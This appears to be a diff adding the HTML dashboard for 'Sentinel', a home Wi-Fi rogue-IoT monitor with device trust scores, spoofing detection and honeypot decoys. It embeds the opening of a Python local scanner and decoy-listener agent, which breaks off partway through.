@@ -1,0 +1,2636 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Sentinel — Live Wi-Fi Rogue IoT Monitor</title>
+
+  <!-- Google Fonts: Inter & JetBrains Mono -->
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet" />
+
+  <!-- Tailwind CSS CDN -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'system-ui', '-apple-system', 'sans-serif'],
+            mono: ['JetBrains Mono', 'ui-monospace', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <style>
+    body {
+      background-color: #f8fafc;
+      color: #0f172a;
+      overflow-x: hidden;
+    }
+    @keyframes slideDown {
+      from { opacity: 0; transform: translateY(-8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+    .animate-slide-down {
+      animation: slideDown 0.25s ease-out forwards;
+    }
+    ::-webkit-scrollbar { width: 6px; height: 6px; }
+    ::-webkit-scrollbar-track { background: #f1f5f9; }
+    ::-webkit-scrollbar-thumb { background: #cbd5e1; border-radius: 9999px; }
+    ::-webkit-scrollbar-thumb:hover { background: #94a3b8; }
+  </style>
+</head>
+<body class="font-sans antialiased min-h-screen flex flex-col">
+
+  <!-- ==================== TOP NAVIGATION HEADER ==================== -->
+  <header class="sticky top-0 z-30 bg-white/95 backdrop-blur border-b border-slate-200">
+    <div class="max-w-[1440px] mx-auto px-4 sm:px-6 py-3 flex flex-wrap items-center justify-between gap-3">
+
+      <!-- Brand & Connection Status -->
+      <div class="flex items-center gap-3">
+        <div class="w-9 h-9 rounded-xl bg-slate-900 text-white flex items-center justify-center shadow-sm shrink-0">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M8.111 16.404a5.5 5.5 0 017.778 0M12 20h.01m-7.08-7.071c3.904-3.905 10.236-3.905 14.141 0M1.394 9.393c5.857-5.857 15.355-5.857 21.213 0" />
+          </svg>
+        </div>
+        <div>
+          <div class="flex items-center gap-2">
+            <h1 class="text-base sm:text-lg font-bold tracking-tight text-slate-900">Sentinel</h1>
+            <span class="hidden sm:inline-block text-slate-300">·</span>
+            <span class="hidden sm:inline-block text-xs font-medium text-slate-500">Live Wi-Fi Rogue IoT Monitor</span>
+          </div>
+          <!-- Connection Status Pill -->
+          <div class="flex items-center gap-2 mt-0.5 flex-wrap">
+            <span id="connPill" class="inline-flex items-center gap-1.5 text-[11px] font-medium px-2 py-0.5 rounded-full bg-amber-50 text-amber-700 border border-amber-200">
+              <span id="connDot" class="w-1.5 h-1.5 rounded-full bg-amber-500"></span>
+              <span id="connText">Demo Mode (Scanner Offline)</span>
+            </span>
+            <button id="btnRetryConn" onclick="pollLocalAgent(true)" class="text-[11px] font-semibold text-slate-600 hover:text-slate-900 underline underline-offset-2 transition">
+              Retry
+            </button>
+          </div>
+        </div>
+      </div>
+
+      <!-- Quick Actions -->
+      <div class="flex flex-wrap items-center gap-2">
+        <!-- Notifications Toggle -->
+        <button id="btnNotif" onclick="toggleNotifications()" class="px-3 py-2 rounded-lg text-xs font-medium border border-slate-200 bg-white hover:bg-slate-50 text-slate-700 transition flex items-center gap-1.5 shadow-sm">
+          <svg id="notifIcon" class="w-4 h-4 text-slate-400" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M15 17h5l-1.405-1.405A2.032 2.032 0 0118 14.158V11a6.002 6.002 0 00-4-5.659V5a2 2 0 10-4 0v.341C7.67 6.165 6 8.388 6 11v3.159c0 .538-.214 1.055-.595 1.436L4 17h5m6 0v1a3 3 0 11-6 0v-1m6 0H9" />
+          </svg>
+          <span id="notifLabel">Notifications: Off</span>
+        </button>
+
+        <!-- Simulate New Device (Demo Mode) -->
+        <button id="btnSimulate" onclick="simulateNewDevice()" class="px-3 py-2 rounded-lg text-xs font-medium border border-slate-200 bg-white hover:bg-slate-50 text-slate-700 transition flex items-center gap-1.5 shadow-sm">
+          <svg class="w-4 h-4 text-amber-500" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M12 4v16m8-8H4" />
+          </svg>
+          Simulate New Device
+        </button>
+
+        <!-- Windows Scanner Setup Primary Button -->
+        <button onclick="openSetupModal()" class="px-3.5 py-2 rounded-lg text-xs font-semibold bg-slate-900 hover:bg-slate-800 text-white transition flex items-center gap-1.5 shadow-sm">
+          <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4" />
+          </svg>
+          Windows Scanner Setup
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- ==================== MAIN WORKSPACE ==================== -->
+  <main class="flex-1 max-w-[1440px] w-full mx-auto px-4 sm:px-6 py-6">
+    <div class="grid grid-cols-1 lg:grid-cols-12 gap-6 items-start">
+
+      <!-- ==================== LEFT / CENTER: LIVE WI-FI MONITOR (~68%) ==================== -->
+      <section class="lg:col-span-8 space-y-5">
+
+        <!-- 4-Card KPI Summary Row -->
+        <div class="grid grid-cols-2 sm:grid-cols-4 gap-3.5">
+          <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+            <p class="text-xs font-medium text-slate-500">Total Devices</p>
+            <p id="kpiTotal" class="text-2xl font-bold text-slate-900 mt-1 font-mono">0</p>
+          </div>
+          <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+            <p class="text-xs font-medium text-slate-500">Mine (Trusted)</p>
+            <p id="kpiMine" class="text-2xl font-bold text-emerald-600 mt-1 font-mono">0</p>
+          </div>
+          <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+            <p class="text-xs font-medium text-slate-500">Not Mine / New</p>
+            <p id="kpiNotMine" class="text-2xl font-bold text-amber-600 mt-1 font-mono">0</p>
+          </div>
+          <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+            <p class="text-xs font-medium text-slate-500">Rogue / Trapped</p>
+            <p id="kpiRogue" class="text-2xl font-bold text-rose-600 mt-1 font-mono">0</p>
+          </div>
+        </div>
+
+        <!-- Instant Join Alert Banner -->
+        <div id="joinAlertBanner" class="hidden animate-slide-down bg-white border border-rose-200 rounded-xl p-4 shadow-sm flex flex-col sm:flex-row sm:items-center justify-between gap-3">
+          <div class="flex items-start gap-3">
+            <div class="w-9 h-9 rounded-lg bg-rose-50 border border-rose-200 flex items-center justify-center text-rose-600 shrink-0 mt-0.5">
+              <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                <path stroke-linecap="round" stroke-linejoin="round" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z" />
+              </svg>
+            </div>
+            <div>
+              <div class="flex items-center gap-2 flex-wrap">
+                <span class="text-xs font-bold uppercase tracking-wider text-rose-600">New Device Joined Wi-Fi</span>
+                <span id="alertTypeBadge" class="inline-flex items-center gap-1 text-[11px] font-semibold px-2 py-0.5 rounded-full bg-slate-100 text-slate-700 border border-slate-200">Unknown</span>
+                <span id="alertRiskBadge" class="text-[11px] font-mono font-semibold px-2 py-0.5 rounded-full bg-rose-50 text-rose-700 border border-rose-200">Risk: 0%</span>
+                <span id="alertTime" class="text-[11px] font-mono text-slate-400">Just now</span>
+              </div>
+              <p id="alertVendor" class="text-sm font-semibold text-slate-900 mt-0.5">Unknown Device</p>
+              <p id="alertMeta" class="text-xs font-mono text-slate-500 mt-0.5">IP: — · MAC: —</p>
+            </div>
+          </div>
+          <div class="flex flex-wrap items-center gap-2 shrink-0">
+            <button onclick="inspectAlertDevice()" class="px-3 py-1.5 rounded-lg text-xs font-semibold bg-slate-900 hover:bg-slate-800 text-white transition">Inspect</button>
+            <button onclick="trustAlertDevice()" class="px-3 py-1.5 rounded-lg text-xs font-semibold bg-emerald-50 hover:bg-emerald-100 text-emerald-700 border border-emerald-200 transition">Mark as Mine</button>
+            <button onclick="trapAlertDevice()" class="px-3 py-1.5 rounded-lg text-xs font-semibold bg-indigo-50 hover:bg-indigo-100 text-indigo-700 border border-indigo-200 transition">Trap in Honeypot</button>
+            <button onclick="dismissAlertBanner()" class="p-1.5 rounded-lg text-slate-400 hover:text-slate-700 hover:bg-slate-100 transition" title="Dismiss">
+              <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/></svg>
+            </button>
+          </div>
+        </div>
+
+        <!-- Interactive Wi-Fi Topology Map Card -->
+        <div class="bg-white border border-slate-200 rounded-xl shadow-sm overflow-hidden">
+          <div class="px-4 py-3 border-b border-slate-200 flex flex-wrap items-center justify-between gap-2">
+            <div class="flex items-center gap-2">
+              <svg class="w-4 h-4 text-slate-700" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                <circle cx="12" cy="12" r="2.5" />
+                <circle cx="5" cy="6" r="2" />
+                <circle cx="19" cy="6" r="2" />
+                <circle cx="5" cy="18" r="2" />
+                <circle cx="19" cy="18" r="2" />
+                <path stroke-linecap="round" d="M10.2 10.5L6.6 7.4M13.8 10.5l3.6-3.1M10.2 13.5l-3.6 3.1M13.8 13.5l3.6 3.1" />
+              </svg>
+              <h2 class="text-xs font-bold uppercase tracking-wider text-slate-800">Interactive Wi-Fi Topology Map</h2>
+              <span id="topoCountBadge" class="text-[11px] font-mono font-semibold px-2 py-0.5 rounded-full bg-slate-100 text-slate-600 border border-slate-200">0 nodes</span>
+            </div>
+            <div class="flex flex-wrap items-center gap-3">
+              <div class="hidden sm:flex items-center gap-2.5 text-[11px] text-slate-500">
+                <span class="inline-flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-emerald-500"></span>Mine</span>
+                <span class="inline-flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-amber-500"></span>Not Mine</span>
+                <span class="inline-flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-rose-500"></span>Rogue</span>
+                <span class="inline-flex items-center gap-1"><span class="w-2 h-2 rounded-full bg-indigo-500"></span>Trapped</span>
+              </div>
+              <button id="btnToggleTopo" onclick="toggleTopologyMap()" class="text-[11px] font-semibold text-slate-600 hover:text-slate-900 px-2 py-1 rounded-md hover:bg-slate-100 transition">
+                Hide Map
+              </button>
+            </div>
+          </div>
+          <div id="topologyBody" class="bg-slate-50/70 p-2 sm:p-3">
+            <svg id="topologySvg" viewBox="0 0 760 310" class="w-full h-auto block select-none" role="img" aria-label="Interactive Wi-Fi Topology Map">
+              <!-- Dynamically rendered -->
+            </svg>
+            <p class="text-[11px] text-slate-400 text-center mt-1">Click any device node to inspect its risk score, XAI breakdown, or assign a custom nickname.</p>
+          </div>
+        </div>
+
+        <!-- Live Devices Table Card -->
+        <div class="bg-white border border-slate-200 rounded-xl shadow-sm overflow-hidden">
+          <!-- Toolbar: Filter Pills + Device Type Filter + Search -->
+          <div class="p-4 border-b border-slate-200 flex flex-col lg:flex-row lg:items-center justify-between gap-3">
+            <div class="flex flex-wrap items-center gap-1 bg-slate-100 p-1 rounded-lg w-fit">
+              <button onclick="setFilter('all')" id="filter-all" class="filter-btn px-3 py-1.5 rounded-md text-xs font-semibold bg-white text-slate-900 shadow-sm transition">All</button>
+              <button onclick="setFilter('mine')" id="filter-mine" class="filter-btn px-3 py-1.5 rounded-md text-xs font-medium text-slate-600 hover:text-slate-900 transition">Mine</button>
+              <button onclick="setFilter('not_mine')" id="filter-not_mine" class="filter-btn px-3 py-1.5 rounded-md text-xs font-medium text-slate-600 hover:text-slate-900 transition">Not Mine</button>
+              <button onclick="setFilter('rogue')" id="filter-rogue" class="filter-btn px-3 py-1.5 rounded-md text-xs font-medium text-slate-600 hover:text-slate-900 transition">Rogue</button>
+              <button onclick="setFilter('trapped')" id="filter-trapped" class="filter-btn px-3 py-1.5 rounded-md text-xs font-medium text-slate-600 hover:text-slate-900 transition">Trapped</button>
+            </div>
+
+            <div class="flex flex-col sm:flex-row items-stretch sm:items-center gap-2">
+              <select id="typeFilterSelect" onchange="setTypeFilter(this.value)" class="px-3 py-1.5 text-xs font-medium bg-slate-50 border border-slate-200 rounded-lg focus:outline-none focus:ring-2 focus:ring-slate-900/10 focus:border-slate-400 text-slate-700">
+                <option value="all">All Device Types</option>
+                <option value="mobile">Mobile</option>
+                <option value="smart_tv">Smart TV</option>
+                <option value="desktop">Desktop / Laptop</option>
+                <option value="router">Router / Gateway</option>
+                <option value="iot">Smart IoT / Camera</option>
+                <option value="printer">Printer</option>
+                <option value="unknown">Unknown Device</option>
+              </select>
+
+              <div class="relative w-full sm:w-56">
+                <svg class="w-4 h-4 text-slate-400 absolute left-3 top-1/2 -translate-y-1/2" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24">
+                  <path stroke-linecap="round" stroke-linejoin="round" d="M21 21l-6-6m2-5a7 7 0 11-14 0 7 7 0 0114 0z" />
+                </svg>
+                <input id="searchInput" type="text" oninput="renderDeviceTable()" placeholder="Search name, vendor, IP..." class="w-full pl-9 pr-3 py-1.5 text-xs bg-slate-50 border border-slate-200 rounded-lg focus:outline-none focus:ring-2 focus:ring-slate-900/10 focus:border-slate-400 text-slate-900 placeholder:text-slate-400" />
+              </div>
+            </div>
+          </div>
+
+          <!-- Responsive Table -->
+          <div class="overflow-x-auto">
+            <table class="w-full text-left border-collapse">
+              <thead>
+                <tr class="bg-slate-50/80 border-b border-slate-200 text-[11px] font-semibold uppercase tracking-wider text-slate-500">
+                  <th class="py-3 px-4">Device Type</th>
+                  <th class="py-3 px-4">Device / Hostname &amp; Vendor</th>
+                  <th class="py-3 px-4">IP &amp; MAC Address</th>
+                  <th class="py-3 px-4">Status</th>
+                  <th class="py-3 px-4">Trust Score</th>
+                  <th class="py-3 px-4 text-right">Quick Action</th>
+                </tr>
+              </thead>
+              <tbody id="deviceTableBody" class="divide-y divide-slate-100 text-sm">
+                <!-- Dynamically populated -->
+              </tbody>
+            </table>
+          </div>
+          <div id="emptyState" class="hidden py-12 text-center text-sm text-slate-500">
+            No devices match your current filter.
+          </div>
+        </div>
+      </section>
+
+      <!-- ==================== RIGHT-SIDE INSPECTOR PANEL (~32%) ==================== -->
+      <aside class="lg:col-span-4 lg:sticky lg:top-20 space-y-4">
+
+        <!-- Selected Device Header Card -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm space-y-3">
+          <div class="flex items-start gap-3">
+            <div id="inspTypeIconBox" class="w-10 h-10 rounded-xl bg-slate-100 border border-slate-200 text-slate-700 flex items-center justify-center shrink-0">
+              <!-- Device Type SVG -->
+            </div>
+            <div class="min-w-0 flex-1">
+              <div class="flex items-center gap-2 flex-wrap">
+                <h2 id="inspVendor" class="text-base font-bold text-slate-900 truncate">Select a Device</h2>
+                <span id="inspStatusBadge" class="px-2 py-0.5 rounded-full text-[11px] font-semibold bg-slate-100 text-slate-600 border border-slate-200">—</span>
+              </div>
+              <p id="inspLabel" class="text-xs text-slate-500 mt-0.5 truncate">—</p>
+              <p id="inspNet" class="text-xs font-mono text-slate-500 mt-1">IP: — · MAC: —</p>
+            </div>
+          </div>
+
+          <!-- Manual Device Type Override -->
+          <div class="flex items-center justify-between gap-2 bg-slate-50 border border-slate-200 rounded-lg px-2.5 py-1.5">
+            <span class="text-[11px] font-semibold text-slate-600">Device Type</span>
+            <select id="inspTypeOverride" onchange="overrideSelectedType(this.value)" class="text-xs font-medium bg-white border border-slate-200 rounded-md px-2 py-1 text-slate-800 focus:outline-none focus:ring-2 focus:ring-slate-900/10">
+              <option value="auto">Auto-Detect</option>
+              <option value="mobile">Mobile</option>
+              <option value="smart_tv">Smart TV</option>
+              <option value="desktop">Desktop / Laptop</option>
+              <option value="router">Router / Gateway</option>
+              <option value="iot">Smart IoT / Camera</option>
+              <option value="printer">Printer</option>
+              <option value="unknown">Unknown Device</option>
+            </select>
+          </div>
+
+          <!-- Custom Device Nickname & Personal Note -->
+          <div class="bg-slate-50 border border-slate-200 rounded-lg p-2.5 space-y-2">
+            <div class="flex items-center justify-between">
+              <span class="text-[11px] font-semibold text-slate-700">Custom Nickname &amp; Notes</span>
+              <button id="btnClearMeta" onclick="clearDeviceMeta()" class="hidden text-[10px] font-semibold text-slate-400 hover:text-rose-600 transition">Reset</button>
+            </div>
+            <div class="flex items-center gap-1.5">
+              <input id="inspNicknameInput" type="text" maxlength="36" onkeydown="if(event.key==='Enter'){saveDeviceMeta();}" placeholder="e.g. Dad's Phone, Hostel Roommate..." class="flex-1 min-w-0 px-2.5 py-1.5 text-xs bg-white border border-slate-200 rounded-md focus:outline-none focus:ring-2 focus:ring-slate-900/10 focus:border-slate-400 text-slate-900 placeholder:text-slate-400" />
+              <button onclick="saveDeviceMeta()" class="px-2.5 py-1.5 rounded-md text-xs font-semibold bg-slate-900 hover:bg-slate-800 text-white transition shrink-0">Save</button>
+            </div>
+            <input id="inspNoteInput" type="text" maxlength="100" onkeydown="if(event.key==='Enter'){saveDeviceMeta();}" placeholder="Optional note (e.g. Allowed guest laptop)..." class="w-full px-2.5 py-1.5 text-[11px] bg-white border border-slate-200 rounded-md focus:outline-none focus:ring-2 focus:ring-slate-900/10 focus:border-slate-400 text-slate-700 placeholder:text-slate-400" />
+          </div>
+
+          <div id="inspPorts" class="flex flex-wrap items-center gap-1"></div>
+
+          <button id="inspTrustBtn" onclick="toggleTrustSelected()" class="w-full py-2 px-3 rounded-lg text-xs font-semibold border border-slate-200 bg-white hover:bg-slate-50 text-slate-800 transition shadow-sm">
+            Mark as Mine
+          </button>
+        </div>
+
+        <!-- NOVELTY 1: IoT Trust Score ("Credit Score") -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+          <div class="flex items-center justify-between mb-2">
+            <span class="text-xs font-semibold text-slate-900">1. IoT Trust Score</span>
+            <span id="inspTrustPill" class="text-xs font-mono font-bold px-2 py-0.5 rounded-md bg-emerald-50 text-emerald-700 border border-emerald-200">95/100 · High Trust</span>
+          </div>
+          <div class="w-full h-2.5 bg-slate-100 rounded-full overflow-hidden">
+            <div id="inspTrustBar" class="h-full bg-emerald-500 rounded-full transition-all duration-500" style="width: 95%"></div>
+          </div>
+          <p class="text-[11px] text-slate-500 mt-2">Dynamic reputation score persisted locally per MAC address.</p>
+        </div>
+
+        <!-- NOVELTY 2: Explainable AI (XAI) Risk Breakdown -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+          <div class="flex items-center justify-between mb-3">
+            <span class="text-xs font-semibold text-slate-900">2. Explainable AI (XAI) Risk Breakdown</span>
+            <span id="inspRiskTotal" class="text-xs font-mono font-semibold text-slate-500">Risk: 5%</span>
+          </div>
+          <div id="inspXaiList" class="space-y-2.5">
+            <!-- Dynamically populated -->
+          </div>
+        </div>
+
+        <!-- NOVELTY 3: MAC-Spoofing & Drift Detection -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+          <div class="flex items-center justify-between mb-1.5">
+            <span class="text-xs font-semibold text-slate-900">3. MAC-Spoofing &amp; Drift Detection</span>
+            <span id="inspDriftBadge" class="px-2 py-0.5 rounded-full text-[11px] font-semibold bg-emerald-50 text-emerald-700 border border-emerald-200">Safe</span>
+          </div>
+          <p id="inspDriftText" class="text-xs text-slate-600 leading-relaxed">
+            No duplicate MAC addresses, IP shifts, or port fingerprint drift detected.
+          </p>
+        </div>
+
+        <!-- NOVELTY 4: Blast Radius Predictor -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm">
+          <div class="flex items-center justify-between mb-1.5">
+            <span class="text-xs font-semibold text-slate-900">4. Blast Radius Predictor</span>
+            <span id="inspBlastLevel" class="px-2 py-0.5 rounded-full text-[11px] font-semibold bg-slate-100 text-slate-600 border border-slate-200">Contained</span>
+          </div>
+          <p class="text-xs text-slate-600 mb-2">
+            Trusted ("Mine") devices on the same Wi-Fi subnet potentially exposed to lateral movement:
+          </p>
+          <div id="inspBlastList" class="flex flex-wrap gap-1.5">
+            <!-- Dynamically populated -->
+          </div>
+        </div>
+
+        <!-- NOVELTY 5: Virtual Honeypot Deception -->
+        <div class="bg-white border border-slate-200 rounded-xl p-4 shadow-sm space-y-3">
+          <div class="flex items-center justify-between gap-2">
+            <div class="flex items-center gap-2">
+              <span class="text-xs font-semibold text-slate-900">5. Virtual Honeypot Deception</span>
+              <span id="hpStatusBadge" class="px-2 py-0.5 rounded-full text-[10px] font-semibold bg-slate-100 text-slate-600 border border-slate-200">Ready</span>
+            </div>
+            <label class="inline-flex items-center gap-1.5 cursor-pointer select-none">
+              <input id="autoTrapToggle" type="checkbox" onchange="toggleAutoTrap()" class="w-3.5 h-3.5 rounded border-slate-300 text-indigo-600 focus:ring-indigo-500" />
+              <span class="text-[11px] font-medium text-slate-600">Auto-Trap</span>
+            </label>
+          </div>
+
+          <!-- Active Virtual Decoy Services -->
+          <div class="bg-indigo-50/60 border border-indigo-100 rounded-lg p-2.5 space-y-1.5">
+            <div class="text-[11px] font-semibold text-indigo-900">Software Decoy Sandbox Services</div>
+            <div class="flex flex-wrap items-center gap-1.5 text-[10px] font-mono text-indigo-700">
+              <span class="px-1.5 py-0.5 rounded bg-white border border-indigo-100">Fake SmartCam Login</span>
+              <span class="px-1.5 py-0.5 rounded bg-white border border-indigo-100">Telnet IoT Shell</span>
+              <span class="px-1.5 py-0.5 rounded bg-white border border-indigo-100">MQTT Broker Decoy</span>
+            </div>
+          </div>
+
+          <div class="flex items-center gap-2">
+            <button id="btnTrapToggle" onclick="toggleTrapSelected()" class="flex-1 py-2 px-3 rounded-lg text-xs font-semibold bg-indigo-600 hover:bg-indigo-700 text-white transition shadow-sm">
+              Trap in Virtual Honeypot
+            </button>
+            <button onclick="sendTestProbe()" class="py-2 px-2.5 rounded-lg text-xs font-semibold bg-amber-50 hover:bg-amber-100 text-amber-800 border border-amber-200 transition shadow-sm" title="Simulate an IoT attack probe against the decoy sandbox">
+              Test Probe
+            </button>
+            <button onclick="exportForensicReport()" class="py-2 px-2.5 rounded-lg text-xs font-semibold bg-white hover:bg-slate-50 text-slate-700 border border-slate-200 transition shadow-sm" title="Download Forensic Incident Report">
+              Export
+            </button>
+          </div>
+
+          <!-- Log Filter Header -->
+          <div class="flex items-center justify-between text-[11px]">
+            <div class="flex items-center gap-1 bg-slate-100 p-0.5 rounded-md">
+              <button id="hpTabDevice" onclick="setHpViewMode('device')" class="px-2 py-0.5 rounded text-[10px] font-semibold bg-white text-slate-900 shadow-sm">Selected</button>
+              <button id="hpTabAll" onclick="setHpViewMode('all')" class="px-2 py-0.5 rounded text-[10px] font-medium text-slate-600 hover:text-slate-900">All Captures (<span id="hpTotalCount">0</span>)</button>
+            </div>
+            <button onclick="clearHoneypotLogs()" class="text-[10px] font-semibold text-slate-400 hover:text-slate-700 transition">Clear Logs</button>
+          </div>
+
+          <div id="hpLogBox" class="bg-slate-50 border border-slate-200 rounded-lg p-2.5 font-mono text-[11px] text-slate-700 space-y-1.5 max-h-44 overflow-y-auto">
+            <div class="text-slate-400">Honeypot standby. Click Trap in Virtual Honeypot or Test Probe to capture forensic activity.</div>
+          </div>
+        </div>
+
+      </aside>
+    </div>
+  </main>
+
+  <!-- ==================== WINDOWS SCANNER SETUP MODAL ==================== -->
+  <div id="setupModal" onclick="if(event.target===this){closeSetupModal();}" class="hidden fixed inset-0 z-50 bg-slate-900/40 backdrop-blur-sm flex items-center justify-center p-4">
+    <div class="bg-white border border-slate-200 rounded-2xl max-w-lg w-full p-6 shadow-xl space-y-5 animate-slide-down">
+      <div class="flex items-start justify-between">
+        <div>
+          <h2 class="text-lg font-bold text-slate-900">Windows Local Scanner Setup</h2>
+          <p class="text-xs text-slate-500 mt-0.5">100% Python 3 standard library — zero pip installs, no Admin rights needed.</p>
+        </div>
+        <button onclick="closeSetupModal()" class="p-1.5 rounded-lg text-slate-400 hover:text-slate-600 hover:bg-slate-100 transition">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M6 18L18 6M6 6l12 12"/></svg>
+        </button>
+      </div>
+
+      <ol class="space-y-3 text-sm text-slate-700">
+        <li class="flex gap-3">
+          <span class="w-6 h-6 rounded-full bg-slate-100 border border-slate-200 text-slate-900 font-bold text-xs flex items-center justify-center shrink-0">1</span>
+          <div>Click <strong class="text-slate-900">Download agent.py</strong> below.</div>
+        </li>
+        <li class="flex gap-3">
+          <span class="w-6 h-6 rounded-full bg-slate-100 border border-slate-200 text-slate-900 font-bold text-xs flex items-center justify-center shrink-0">2</span>
+          <div>Click <strong class="text-slate-900">Download start_scanner.bat</strong> and save both files in the <strong>same folder</strong>.</div>
+        </li>
+        <li class="flex gap-3">
+          <span class="w-6 h-6 rounded-full bg-slate-100 border border-slate-200 text-slate-900 font-bold text-xs flex items-center justify-center shrink-0">3</span>
+          <div>Double-click <code class="font-mono text-xs bg-slate-100 px-1.5 py-0.5 rounded">start_scanner.bat</code> (requires Python 3). Sentinel will switch to <span class="text-emerald-600 font-semibold">Live Wi-Fi Connected</span> within 4 seconds.</div>
+        </li>
+      </ol>
+
+      <div class="grid grid-cols-1 sm:grid-cols-2 gap-3 pt-1">
+        <button onclick="downloadAgentPy()" class="py-2.5 px-4 rounded-xl text-xs font-semibold bg-slate-900 hover:bg-slate-800 text-white transition flex items-center justify-center gap-2 shadow-sm">
+          <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"/></svg>
+          Download agent.py
+        </button>
+        <button onclick="downloadStartBat()" class="py-2.5 px-4 rounded-xl text-xs font-semibold bg-white hover:bg-slate-50 text-slate-800 border border-slate-300 transition flex items-center justify-center gap-2 shadow-sm">
+          <svg class="w-4 h-4" fill="none" stroke="currentColor" stroke-width="2" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M4 16v1a3 3 0 003 3h10a3 3 0 003-3v-1m-4-4l-4 4m0 0l-4-4m4 4V4"/></svg>
+          Download start_scanner.bat
+        </button>
+      </div>
+
+      <div class="bg-slate-50 border border-slate-200 rounded-xl p-3 text-[11px] text-slate-500 leading-relaxed">
+        <strong class="text-slate-700">HTTPS / GitHub Pages Note:</strong> If Chrome or Edge asks permission to access your local network when connecting to <code class="font-mono">127.0.0.1:5000</code>, click <strong>Allow</strong> once.
+      </div>
+    </div>
+  </div>
+
+  <!-- Toast Container -->
+  <div id="toastBox" class="fixed bottom-4 right-4 z-50 flex flex-col gap-2 max-w-xs w-full pointer-events-none"></div>
+
+  <!-- ==================== EMBEDDED DOWNLOADABLE SCRIPTS (SAFE PLAIN TEXT) ==================== -->
+  <script type="text/plain" id="agent-py-source">#!/usr/bin/env python3
+"""
+Sentinel - Zero-Dependency Windows Wi-Fi & Hotspot Scanner + Live Virtual Honeypot
+Uses only Python 3 standard library. No pip install or Admin rights required.
+Serves live devices at http://127.0.0.1:5000/api/devices
+Live Decoy Listeners: HTTP SmartCam (:8888), Telnet IoT Shell (:2323), MQTT Broker (:18830)
+"""
+
+import json
+import re
+import socket
+import subprocess
+import sys
+import threading
+import time
+from concurrent.futures import ThreadPoolExecutor
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+from urllib.parse import parse_qs
+
+HOST = "127.0.0.1"
+PORT = 5000
+DECOY_HTTP_PORT = 8888
+DECOY_TELNET_PORT = 2323
+DECOY_MQTT_PORT = 18830
+SCAN_INTERVAL = 5
+CHECK_PORTS = [22, 23, 80, 443, 554, 1883, 8080, 135, 445, 3389, 8008, 8009, 8060, 9100, 62078]
+CREATE_NO_WINDOW = getattr(subprocess, "CREATE_NO_WINDOW", 0)
+
+state_lock = threading.Lock()
+honeypot_lock = threading.Lock()
+device_history = {}
+hostname_cache = {}
+honeypot_events = []
+honeypot_active_ports = []
+
+latest_snapshot = {
+    "status": "ok",
+    "scan_ready": False,
+    "local_ip": "127.0.0.1",
+    "subnet": "192.168.1.0/24",
+    "timestamp": time.time(),
+    "devices": [],
+    "honeypot": {
+        "active": False,
+        "ports": [],
+        "events": []
+    }
+}
+
+
+def record_honeypot_event(service, src_ip, detail):
+    """Store a real captured honeypot interaction."""
+    entry = {
+        "time": time.strftime("%H:%M:%S"),
+        "timestamp": time.time(),
+        "service": service,
+        "ip": src_ip,
+        "detail": detail
+    }
+    with honeypot_lock:
+        honeypot_events.insert(0, entry)
+        if len(honeypot_events) > 60:
+            del honeypot_events[60:]
+    print(f"[HONEYPOT {service}] {src_ip} -> {detail}")
+
+
+DECOY_LOGIN_HTML = """<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>SmartCam Pro HD - Device Login</title>
+  <style>
